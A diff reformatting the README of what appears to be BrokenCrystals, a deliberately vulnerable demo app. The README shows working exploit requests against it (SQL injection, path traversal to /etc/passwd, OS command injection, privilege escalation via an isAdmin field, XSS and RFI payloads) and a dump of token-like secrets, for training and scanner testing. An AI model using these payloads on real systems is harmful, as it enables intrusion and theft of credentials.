@@ -283,17 +283,19 @@ E2E_TARGET=http://localhost:3000 npm run test:e2e
 - **Full Path Disclosure** - An error returned by the server includes the full path of the file where the error has occurred. The error can be triggered by passing a specially crafted value as a parameter.
   <details>
     <summary>Example of Full Path Disclosure</summary>
-    ```bash
-    curl  -H "x-product-name: Opal'" https://qa.brokencrystals.com/api/products/views
-    ```
-    Response:
-    ```json
-    {
-      "error": "UPDATE product SET views_count = views_count + 1 WHERE name = 'Opal'' - unterminated quoted string at or near \"'Opal''\"",
-      "location": "/usr/src/app/dist/products/products.controller.js"
-    }
-    ```
-    The location field in the JSON response reveals the full internal file path: /usr/src/app/dist/products/products.controller.js. This is sensitive information that should not be exposed to users, as it provides insights into the server's directory structure.
+
+  ```bash
+  curl  -H "x-product-name: Opal'" https://qa.brokencrystals.com/api/products/views
+  ```
+  Response:
+  ```json
+  {
+    "error": "UPDATE product SET views_count = views_count + 1 WHERE name = 'Opal'' - unterminated quoted string at or near \"'Opal''\"",
+    "location": "/usr/src/app/dist/products/products.controller.js"
+  }
+  ```
+  The location field in the JSON response reveals the full internal file path: /usr/src/app/dist/products/products.controller.js. This is sensitive information that should not be exposed to users, as it provides insights into the server's directory structure.
+
   </details>
 
 - **Headers Security Check** - The application is configured with misconfigured security headers. The list of headers is available in the headers.configurator.interceptor.ts file. A user can pass the _no-sec-headers_ query param to any API to prevent the server from sending the headers.
@@ -309,7 +311,9 @@ E2E_TARGET=http://localhost:3000 npm run test:e2e
 - **CSS Injection** - The login page is vulnerable to CSS Injections through a URL parameter: https://brokencrystals.com/userlogin?logobgcolor=transparent.
   <details>
     <summary>Example of CSS Injection</summary>
-    ![Example of CSS Injection](docs/css_injection.gif)
+
+  ![Example of CSS Injection](docs/css_injection.gif)
+
   </details>
 
 - **HTTP Method fuzzer** - The server supports uploading, deletion, and getting the content of a file via /put.raw addition to the URL. The actual implementation using a regular upload endpoint of the server and the /put.raw endpoint is mapped in Nginx.
@@ -342,116 +346,117 @@ E2E_TARGET=http://localhost:3000 npm run test:e2e
 
   1.  Accessing the `/etc/hosts` File with GET /api/file/raw
 
-      ```bash
-      curl https://brokencrystals.com/api/file/raw\?path\=/etc/hosts
-      ```
+  ```bash
+  curl https://brokencrystals.com/api/file/raw\?path\=/etc/hosts
+  ```
 
-      Example Response:
+  Example Response:
 
-      ```text
-      # Kubernetes-managed hosts file.
-      127.0.0.1       localhost
-      ::1     localhost ip6-localhost ip6-loopback
-      fe00::0 ip6-localnet
-      fe00::0 ip6-mcastprefix
-      fe00::1 ip6-allnodes
-      fe00::2 ip6-allrouters
-      10.0.46.108     brokencrystals-56b48bd6f9-j4x8c
+  ```text
+  # Kubernetes-managed hosts file.
+  127.0.0.1       localhost
+  ::1     localhost ip6-localhost ip6-loopback
+  fe00::0 ip6-localnet
+  fe00::0 ip6-mcastprefix
+  fe00::1 ip6-allnodes
+  fe00::2 ip6-allrouters
+  10.0.46.108     brokencrystals-56b48bd6f9-j4x8c
 
-      # Entries added by HostAliases.
-      127.0.0.1       postgres        keycloak-postgres       keycloak        nodejs  proxy   repeater        db      brokencrystals.local
-      ```
+  # Entries added by HostAliases.
+  127.0.0.1       postgres        keycloak-postgres       keycloak        nodejs  proxy   repeater        db      brokencrystals.local
+  ```
 
   2.  Accessing the `/etc/hosts` File with GET /api/file/
 
-           ```bash
-           curl https://brokencrystals.com/api/file\?path\=/etc/hosts
-           ```
+  ```bash
+  curl https://brokencrystals.com/api/file\?path\=/etc/hosts
+  ```
 
-           Example Response:
+  Example Response:
 
-           ```text
-           # Kubernetes-managed hosts file.
-           127.0.0.1       localhost
-           ::1     localhost ip6-localhost ip6-loopback
-           fe00::0 ip6-localnet
-           fe00::0 ip6-mcastprefix
-           fe00::1 ip6-allnodes
-           fe00::2 ip6-allrouters
-           10.0.46.108     brokencrystals-56b48bd6f9-j4x8c
+  ```text
+  # Kubernetes-managed hosts file.
+  127.0.0.1       localhost
+  ::1     localhost ip6-localhost ip6-loopback
+  fe00::0 ip6-localnet
+  fe00::0 ip6-mcastprefix
+  fe00::1 ip6-allnodes
+  fe00::2 ip6-allrouters
+  10.0.46.108     brokencrystals-56b48bd6f9-j4x8c
 
-           # Entries added by HostAliases.
-           127.0.0.1       postgres        keycloak-postgres       keycloak        nodejs  proxy   repeater        db      brokencrystals.local
-           ```
+  # Entries added by HostAliases.
+  127.0.0.1       postgres        keycloak-postgres       keycloak        nodejs  proxy   repeater        db      brokencrystals.local
+  ```
 
   3.  Accessing the `/etc/passwd` File via gRPC `FileService/ReadFile`
 
-      ```bash
-      grpcurl -plaintext -proto src/grpc/file.proto -d '{"path": "/etc/passwd"}' localhost:5000 file.FileService/ReadFile
-      ```
+  ```bash
+  grpcurl -plaintext -proto src/grpc/file.proto -d '{"path": "/etc/passwd"}' localhost:5000 file.FileService/ReadFile
+  ```
 
       </details>
 
 - **Mass Assignment** - You can add to user admin privileges upon creating user or updating userdata. When you are creating a new user /api/users/basic you can use additional hidden field in body request { ... "isAdmin" : true }. If you are trying to edit userdata with PUT request /api/users/one/{email}/info you can add this additional field mentioned above. For checking admin permissions there is one more endpoint: /api/users/one/{email}/adminpermission.
   <details>
     <summary>Hidden Field Exploitation for Privilege Escalation</summary>
-      1. Creating a Regular User
 
-      ```bash
-      curl 'https://brokencrystals.com/api/users/basic' -X POST \
-        -H 'Content-Type: application/json' \
-        --data-raw '{"email":"regular_user","firstName":"John","lastName":"Doe","company":"Test","cardNumber":"123","phoneNumber":"555-1234","password":"password123","op":"basic"}'
-      ```
+  1. Creating a Regular User
 
-      2. Login as Regular User
+  ```bash
+  curl 'https://brokencrystals.com/api/users/basic' -X POST \
+    -H 'Content-Type: application/json' \
+    --data-raw '{"email":"regular_user","firstName":"John","lastName":"Doe","company":"Test","cardNumber":"123","phoneNumber":"555-1234","password":"password123","op":"basic"}'
+  ```
 
-      ```bash
-      curl 'https://brokencrystals.com/api/auth/login' -X POST \
-        -H 'Content-Type: application/json' \
-        --data-raw '{"user":"regular_user","password":"password123","op":"basic"}'
-      ```
+  2. Login as Regular User
 
-      The response will contain an authorization token:
+  ```bash
+  curl 'https://brokencrystals.com/api/auth/login' -X POST \
+    -H 'Content-Type: application/json' \
+    --data-raw '{"user":"regular_user","password":"password123","op":"basic"}'
+  ```
 
-      ```
-      {"auth-token":"eyJ0eXAiOiJKV1QiLCJhbGci..."}
-      ```
+  The response will contain an authorization token:
 
-      3. Verify No Admin Permissions for Regular User
+  ```
+  {"auth-token":"eyJ0eXAiOiJKV1QiLCJhbGci..."}
+  ```
 
-      ```bash
-      curl 'https://brokencrystals.com/api/users/one/regular_user/adminpermission' \
-        -H 'authorization: eyJ0eXAiOiJKV1QiLCJhbGci...'
-      ```
+  3. Verify No Admin Permissions for Regular User
 
-      Response returns `false`, indicating no admin permissions.
+  ```bash
+  curl 'https://brokencrystals.com/api/users/one/regular_user/adminpermission' \
+    -H 'authorization: eyJ0eXAiOiJKV1QiLCJhbGci...'
+  ```
 
-      4. Creating a User with Admin Privileges (Exploiting the Vulnerability)
+  Response returns `false`, indicating no admin permissions.
 
-      ```bash
-      curl 'https://brokencrystals.com/api/users/basic' -X POST \
-        -H 'Content-Type: application/json' \
-        --data-raw '{"isAdmin":true,"email":"admin_user","firstName":"Admin","lastName":"User","company":"Test","cardNumber":"123","phoneNumber":"555-5678","password":"password123","op":"basic"}'
-      ```
+  4. Creating a User with Admin Privileges (Exploiting the Vulnerability)
 
-      5. Login as Admin User
+  ```bash
+  curl 'https://brokencrystals.com/api/users/basic' -X POST \
+    -H 'Content-Type: application/json' \
+    --data-raw '{"isAdmin":true,"email":"admin_user","firstName":"Admin","lastName":"User","company":"Test","cardNumber":"123","phoneNumber":"555-5678","password":"password123","op":"basic"}'
+  ```
 
-      ```bash
-      curl 'https://brokencrystals.com/api/auth/login' -X POST \
-        -H 'Content-Type: application/json' \
-        --data-raw '{"user":"admin_user","password":"password123","op":"basic"}'
-      ```
+  5. Login as Admin User
 
-      This will return another authorization token for the admin user.
+  ```bash
+  curl 'https://brokencrystals.com/api/auth/login' -X POST \
+    -H 'Content-Type: application/json' \
+    --data-raw '{"user":"admin_user","password":"password123","op":"basic"}'
+  ```
 
-      6. Verify Admin Permissions for the Admin User
+  This will return another authorization token for the admin user.
 
-      ```bash
-      curl 'https://brokencrystals.com/api/users/one/admin_user/adminpermission' \
-        -H 'authorization: eyJ0eXAiOiJKV1QiLCJhbGci...'
-      ```
+  6. Verify Admin Permissions for the Admin User
 
-      Response returns `true`, confirming admin permissions have been granted.
+  ```bash
+  curl 'https://brokencrystals.com/api/users/one/admin_user/adminpermission' \
+    -H 'authorization: eyJ0eXAiOiJKV1QiLCJhbGci...'
+  ```
+
+  Response returns `true`, confirming admin permissions have been granted.
 
   </details>
 
@@ -459,19 +464,19 @@ E2E_TARGET=http://localhost:3000 npm run test:e2e
     <details>
       <summary>Example exposed database connection string</summary>
 
-      ```bash
-      curl http://brokencrystals.com/api/config
-      ```
+    ```bash
+    curl http://brokencrystals.com/api/config
+    ```
 
-      The server responds with configuration details:
+    The server responds with configuration details:
 
-      ```json
-      {
-        "awsBucket": "https://neuralegion-open-bucket.s3.amazonaws.com",
-        "sql": "postgres://bc:bc@postgres:5432/bc",
-        "googlemaps": "AIzaSyD2wIxpYCuNI0Zjt8kChs2hLTS5abVQfRQ"
-      }
-      ```
+    ```json
+    {
+      "awsBucket": "https://neuralegion-open-bucket.s3.amazonaws.com",
+      "sql": "postgres://bc:bc@postgres:5432/bc",
+      "googlemaps": "AIzaSyD2wIxpYCuNI0Zjt8kChs2hLTS5abVQfRQ"
+    }
+    ```
 
     </details>
 
@@ -481,40 +486,40 @@ E2E_TARGET=http://localhost:3000 npm run test:e2e
     <details>
       <summary>Example Exploitation</summary>
 
-      To demonstrate an OS Command Injection attack, you can use the following `curl` command:
+    To demonstrate an OS Command Injection attack, you can use the following `curl` command:
 
-      ```bash
-      $ curl 'https://brokencrystals.com/api/spawn?command=uname%20-a'
-      ```
+    ```bash
+    $ curl 'https://brokencrystals.com/api/spawn?command=uname%20-a'
+    ```
 
-      The response includes a result of code execution:
+    The response includes a result of code execution:
 
-      ```
-      Linux brokencrystals-5b9b6759cb-66vvt 6.1.115-126.197.amzn2023.x86_64 #1 SMP PREEMPT_DYNAMIC Tue Nov  5 17:36:57 UTC 2024 x86_64 Linux
-      ```
+    ```
+    Linux brokencrystals-5b9b6759cb-66vvt 6.1.115-126.197.amzn2023.x86_64 #1 SMP PREEMPT_DYNAMIC Tue Nov  5 17:36:57 UTC 2024 x86_64 Linux
+    ```
 
-      To demonstrate the attack via gRPC:
+    To demonstrate the attack via gRPC:
 
-      ```bash
-      grpcurl -plaintext -proto src/grpc/os.proto -d '{"command": "id"}' localhost:5000 os.OsService/RunCommand
-      ```
+    ```bash
+    grpcurl -plaintext -proto src/grpc/os.proto -d '{"command": "id"}' localhost:5000 os.OsService/RunCommand
+    ```
 
     </details>
 
     <details>
       <summary>Another Example Exploitation on graphQL</summary>
 
-      To demonstrate another SSTI attack, you can use the following `curl` command:
+    To demonstrate another SSTI attack, you can use the following `curl` command:
 
-      ```bash
-      curl -i -X POST -H Content-Type:application/json -H Accept:application/json 'https://brokencrystals.com/graphql' -d '{"query":"query ($getCommandResult_command: String!) { getCommandResult (command: $getCommandResult_command) }" ,"variables":{"getCommandResult_command":"/bin/cat /etc/passwd "}}'
-      ```
+    ```bash
+    curl -i -X POST -H Content-Type:application/json -H Accept:application/json 'https://brokencrystals.com/graphql' -d '{"query":"query ($getCommandResult_command: String!) { getCommandResult (command: $getCommandResult_command) }" ,"variables":{"getCommandResult_command":"/bin/cat /etc/passwd "}}'
+    ```
 
-      The response includes a result of code execution:
+    The response includes a result of code execution:
 
-      ```
-      {"data":{"getCommandResult":"root:x:0:0:root:/root:/bin/sh\nbin:x:1:1:bin:/bin:/sbin/nologin\ndaemon:x:2:2:daemon:/sbin:/sbin/nologin\nlp:x:4:7:lp:/var/spool/lpd:/sbin/nologin\nsync:x:5:0:sync:/sbin:/bin/sync\nshutdown:x:6:0:shutdown:/sbin:/sbin/shutdown\nhalt:x:7:0:halt:/sbin:/sbin/halt\nmail:x:8:12:mail:/var/mail:/sbin/nologin\nnews:x:9:13:news:/usr/lib/news:/sbin/nologin\nuucp:x:10:14:uucp:/var/spool/uucppublic:/sbin/nologin\ncron:x:16:16:cron:/var/spool/cron:/sbin/nologin\nftp:x:21:21::/var/lib/ftp:/sbin/nologin\nsshd:x:22:22:sshd:/dev/null:/sbin/nologin\ngames:x:35:35:games:/usr/games:/sbin/nologin\nntp:x:123:123:NTP:/var/empty:/sbin/nologin\nguest:x:405:100:guest:/dev/null:/sbin/nologin\nnobody:x:65534:65534:nobody:/:/sbin/nologin\nnode:x:1000:1000::/home/node:/bin/sh\n"}}%
-      ```
+    ```
+    {"data":{"getCommandResult":"root:x:0:0:root:/root:/bin/sh\nbin:x:1:1:bin:/bin:/sbin/nologin\ndaemon:x:2:2:daemon:/sbin:/sbin/nologin\nlp:x:4:7:lp:/var/spool/lpd:/sbin/nologin\nsync:x:5:0:sync:/sbin:/bin/sync\nshutdown:x:6:0:shutdown:/sbin:/sbin/shutdown\nhalt:x:7:0:halt:/sbin:/sbin/halt\nmail:x:8:12:mail:/var/mail:/sbin/nologin\nnews:x:9:13:news:/usr/lib/news:/sbin/nologin\nuucp:x:10:14:uucp:/var/spool/uucppublic:/sbin/nologin\ncron:x:16:16:cron:/var/spool/cron:/sbin/nologin\nftp:x:21:21::/var/lib/ftp:/sbin/nologin\nsshd:x:22:22:sshd:/dev/null:/sbin/nologin\ngames:x:35:35:games:/usr/games:/sbin/nologin\nntp:x:123:123:NTP:/var/empty:/sbin/nologin\nguest:x:405:100:guest:/dev/null:/sbin/nologin\nnobody:x:65534:65534:nobody:/:/sbin/nologin\nnode:x:1000:1000::/home/node:/bin/sh\n"}}%
+    ```
 
     </details>
 
@@ -522,44 +527,44 @@ E2E_TARGET=http://localhost:3000 npm run test:e2e
     <details>
       <summary>Example Exploitation of Secret Tokens</summary>
 
-      To demonstrate the exposure of secret tokens, you can use the following `curl` commands:
+    To demonstrate the exposure of secret tokens, you can use the following `curl` commands:
 
-        ```bash
-        curl https://brokencrystals.com/api/secrets
-        ```
+    ```bash
+    curl https://brokencrystals.com/api/secrets
+    ```
 
-        Response:
+    Response:
 
-        ```json
-        {
-          "codeclimate": "CODECLIMATE_REPO_TOKEN=62864c476ade6ab9d10d0ce0901ae2c211924852a28c5f960ae5165c1fdfec73",
-          "facebook": "EAACEdEose0cBAHyDF5HI5o2auPWv3lPP3zNYuWWpjMrSaIhtSvX73lsLOcas5k8GhC5HgOXnbF3rXRTczOpsbNb54CQL8LcQEMhZAWAJzI0AzmL23hZByFAia5avB6Q4Xv4u2QVoAdH0mcJhYTFRpyJKIAyDKUEBzz0GgZDZD",
-          "google_b64": "QUl6YVN5RGFHbVdLYTRKc1haLUhqR3c3SVNMbl8zbmFtQkdld1Fl",
-          "google_oauth": "188968487735-c7hh7k87juef6vv84697sinju2bet7gn.apps.googleusercontent.com",
-          "google_oauth_token": "ya29.a0TgU6SMDItdQQ9J7j3FVgJuByTTevl0FThTEkBs4pA4-9tFREyf2cfcL-_JU6Trg1O0NWwQKie4uGTrs35kmKlxohWgcAl8cg9DTxRx-UXFS-S1VYPLVtQLGYyNTfGp054Ad3ej73-FIHz3RZY43lcKSorbZEY4BI",
-          "heroku": "herokudev.staging.endosome.975138 pid=48751 request_id=0e9a8698-a4d2-4925-a1a5-113234af5f60",
-          "hockey_app": "HockeySDK: 203d3af93f4a218bfb528de08ae5d30ff65e1cf",
-          "outlook": "https://outlook.office.com/webhook/7dd49fc6-1975-443d-806c-08ebe8f81146@a532313f-11ec-43a2-9a7a-d2e27f4f3478/IncomingWebhook/8436f62b50ab41b3b93ba1c0a50a0b88/eff4cd58-1bb8-4899-94de-795f656b4a18",
-          "paypal": "access_token$production$x0lb4r69dvmmnufd$3ea7cb281754b7da7dac131ef5783321",
-          "slack": "xoxo-175588824543-175748345725-176608801663-826315f84e553d482bb7e73e8322sdf3"
-        }
-        ```
+    ```json
+    {
+      "codeclimate": "CODECLIMATE_REPO_TOKEN=62864c476ade6ab9d10d0ce0901ae2c211924852a28c5f960ae5165c1fdfec73",
+      "facebook": "EAACEdEose0cBAHyDF5HI5o2auPWv3lPP3zNYuWWpjMrSaIhtSvX73lsLOcas5k8GhC5HgOXnbF3rXRTczOpsbNb54CQL8LcQEMhZAWAJzI0AzmL23hZByFAia5avB6Q4Xv4u2QVoAdH0mcJhYTFRpyJKIAyDKUEBzz0GgZDZD",
+      "google_b64": "QUl6YVN5RGFHbVdLYTRKc1haLUhqR3c3SVNMbl8zbmFtQkdld1Fl",
+      "google_oauth": "188968487735-c7hh7k87juef6vv84697sinju2bet7gn.apps.googleusercontent.com",
+      "google_oauth_token": "ya29.a0TgU6SMDItdQQ9J7j3FVgJuByTTevl0FThTEkBs4pA4-9tFREyf2cfcL-_JU6Trg1O0NWwQKie4uGTrs35kmKlxohWgcAl8cg9DTxRx-UXFS-S1VYPLVtQLGYyNTfGp054Ad3ej73-FIHz3RZY43lcKSorbZEY4BI",
+      "heroku": "herokudev.staging.endosome.975138 pid=48751 request_id=0e9a8698-a4d2-4925-a1a5-113234af5f60",
+      "hockey_app": "HockeySDK: 203d3af93f4a218bfb528de08ae5d30ff65e1cf",
+      "outlook": "https://outlook.office.com/webhook/7dd49fc6-1975-443d-806c-08ebe8f81146@a532313f-11ec-43a2-9a7a-d2e27f4f3478/IncomingWebhook/8436f62b50ab41b3b93ba1c0a50a0b88/eff4cd58-1bb8-4899-94de-795f656b4a18",
+      "paypal": "access_token$production$x0lb4r69dvmmnufd$3ea7cb281754b7da7dac131ef5783321",
+      "slack": "xoxo-175588824543-175748345725-176608801663-826315f84e553d482bb7e73e8322sdf3"
+    }
+    ```
 
-        ```bash
-        curl https://brokencrystals.com/api/config
-        ```
+    ```bash
+    curl https://brokencrystals.com/api/config
+    ```
 
-        Response:
+    Response:
 
-        ```json
-        {
-          "awsBucket": "https://neuralegion-open-bucket.s3.amazonaws.com",
-          "sql": "postgres://bc:bc@postgres:5432/bc",
-          "googlemaps": "AIzaSyD2wIxpYCuNI0Zjt8kChs2hLTS5abVQfRQ"
-        }
-        ```
+    ```json
+    {
+      "awsBucket": "https://neuralegion-open-bucket.s3.amazonaws.com",
+      "sql": "postgres://bc:bc@postgres:5432/bc",
+      "googlemaps": "AIzaSyD2wIxpYCuNI0Zjt8kChs2hLTS5abVQfRQ"
+    }
+    ```
 
-        These responses reveal sensitive information, such as API keys, database connection strings, and other tokens, which should not be publicly accessible.
+    These responses reveal sensitive information, such as API keys, database connection strings, and other tokens, which should not be publicly accessible.
 
     </details>
 
@@ -794,12 +799,14 @@ E2E_TARGET=http://localhost:3000 npm run test:e2e
 
   <details>
     <summary>Demo of Hidden Upload XSS</summary>
+
   - Go to `/hidden-upload`, set filename to `<img src=x onerror=alert(1)>`, and upload an SVG; the filename is injected as HTML and the SVG is returned as a data URL.
 
   </details>
 
   <details>
     <summary>Demo of Hidden Upload File Upload</summary>
+
   - Upload any image (including crafted SVG) to `/hidden-upload`; the backend stores it under `uploads/hidden` and returns a data URL without further validation of content.
 
   </details>
@@ -808,6 +815,7 @@ E2E_TARGET=http://localhost:3000 npm run test:e2e
 
   <details>
     <summary>Demo of Safe Files RFI</summary>
+
   - POST `{ "name": "test", "url": "https://filedealer.nexploit.app/rfi.md5.txt" }` to `/api/safe-files` to have the server fetch and return remote content.
 
   </details>
@@ -816,6 +824,7 @@ E2E_TARGET=http://localhost:3000 npm run test:e2e
 
   <details>
     <summary>Demo of Products SQL Injection</summary>
+
   - Call `/api/products/search?name=' OR 1=1 --` to dump all products due to unsanitized interpolation.
 
   </details>
@@ -824,6 +833,7 @@ E2E_TARGET=http://localhost:3000 npm run test:e2e
 
   <details>
     <summary>Demo of /api/users/me BOPLA</summary>
+
   - PUT to `/api/users/me` with `{ "password": "newpass", "isAdmin": true }` to overwrite sensitive fields for the authenticated user.
 
   </details>
@@ -831,41 +841,42 @@ E2E_TARGET=http://localhost:3000 npm run test:e2e
 - **JavaScript Vulnerabilities Scanning** - Index.html includes an older version of several javascript libraries.
   <details>
     <summary>Example of exploit</summary>
-      ### List of URLs with Known Vulnerabilities
 
-      ```text
-      CVE-2020-11022 - https://brokencrystals.com/assets/vendor/jquery/jquery.min.js
-      CVE-2020-11023 - https://brokencrystals.com/assets/vendor/jquery/jquery.min.js
-      CVE-2024-6531 - https://brokencrystals.com/assets/vendor/bootstrap/js/bootstrap.bundle.js
-      CVE-2024-6531 - https://brokencrystals.com/assets/vendor/bootstrap/js/bootstrap.bundle.min.js
-      CVE-2024-6531 - https://brokencrystals.com/assets/vendor/bootstrap/js/bootstrap.js
-      CVE-2024-6531 - https://brokencrystals.com/assets/vendor/bootstrap/js/bootstrap.min.js
-      CVE-2025-26791 - https://brokencrystals.com/swagger/swagger-ui-bundle.js
-      ```
+  ### List of URLs with Known Vulnerabilities
 
-      ### Finding Known Vulnerabilities with Retire.js
+  ```text
+  CVE-2020-11022 - https://brokencrystals.com/assets/vendor/jquery/jquery.min.js
+  CVE-2020-11023 - https://brokencrystals.com/assets/vendor/jquery/jquery.min.js
+  CVE-2024-6531 - https://brokencrystals.com/assets/vendor/bootstrap/js/bootstrap.bundle.js
+  CVE-2024-6531 - https://brokencrystals.com/assets/vendor/bootstrap/js/bootstrap.bundle.min.js
+  CVE-2024-6531 - https://brokencrystals.com/assets/vendor/bootstrap/js/bootstrap.js
+  CVE-2024-6531 - https://brokencrystals.com/assets/vendor/bootstrap/js/bootstrap.min.js
+  CVE-2025-26791 - https://brokencrystals.com/swagger/swagger-ui-bundle.js
+  ```
 
-      Retire.js is a tool that helps identify known vulnerabilities in JavaScript libraries. Below is an example of using Retire.js to scan a downloaded JavaScript file for vulnerabilities:
+  ### Finding Known Vulnerabilities with Retire.js
 
-      ```bash
-      # Download the JavaScript file
-      /app # curl https://brokencrystals.com/assets/vendor/bootstrap/js/bootstrap.min.js -o bootstrap.min.js
+  Retire.js is a tool that helps identify known vulnerabilities in JavaScript libraries. Below is an example of using Retire.js to scan a downloaded JavaScript file for vulnerabilities:
 
-      # Scan the file with Retire.js
-      /app # retire --js bootstrap.min.js
-      ```
+  ```bash
+  # Download the JavaScript file
+  /app # curl https://brokencrystals.com/assets/vendor/bootstrap/js/bootstrap.min.js -o bootstrap.min.js
 
-      #### Output:
-      ```
-      ↳ bootstrap 4.1.0 has known vulnerabilities:
-        - severity: medium; summary: XSS in collapse data-parent attribute; CVE: CVE-2018-14040; https://github.com/twbs/bootstrap/issues/20184
-        - severity: medium; summary: XSS in data-container property of tooltip; CVE: CVE-2018-14042; https://github.com/twbs/bootstrap/issues/20184
-        - severity: medium; summary: XSS in data-target property of scrollspy; CVE: CVE-2018-14041; https://github.com/advisories/GHSA-pj7m-g53m-7638
-        - severity: medium; summary: XSS in data-template, data-content, and data-title properties of tooltip/popover; CVE: CVE-2019-8331; https://github.com/advisories/GHSA-9v3m-8fp8-mj99
-        - severity: medium; summary: Bootstrap Cross-Site Scripting (XSS) vulnerability; CVE: CVE-2024-6531; https://github.com/advisories/GHSA-vc8w-jr9v-vj7f
-      ```
+  # Scan the file with Retire.js
+  /app # retire --js bootstrap.min.js
+  ```
 
-      This output highlights the vulnerabilities found in the specified JavaScript file, along with their severity, descriptions, and references for further details.
+  #### Output:
+  ```
+  ↳ bootstrap 4.1.0 has known vulnerabilities:
+    - severity: medium; summary: XSS in collapse data-parent attribute; CVE: CVE-2018-14040; https://github.com/twbs/bootstrap/issues/20184
+    - severity: medium; summary: XSS in data-container property of tooltip; CVE: CVE-2018-14042; https://github.com/twbs/bootstrap/issues/20184
+    - severity: medium; summary: XSS in data-target property of scrollspy; CVE: CVE-2018-14041; https://github.com/advisories/GHSA-pj7m-g53m-7638
+    - severity: medium; summary: XSS in data-template, data-content, and data-title properties of tooltip/popover; CVE: CVE-2019-8331; https://github.com/advisories/GHSA-9v3m-8fp8-mj99
+    - severity: medium; summary: Bootstrap Cross-Site Scripting (XSS) vulnerability; CVE: CVE-2024-6531; https://github.com/advisories/GHSA-vc8w-jr9v-vj7f
+  ```
+
+  This output highlights the vulnerabilities found in the specified JavaScript file, along with their severity, descriptions, and references for further details.
 
   </details>
 
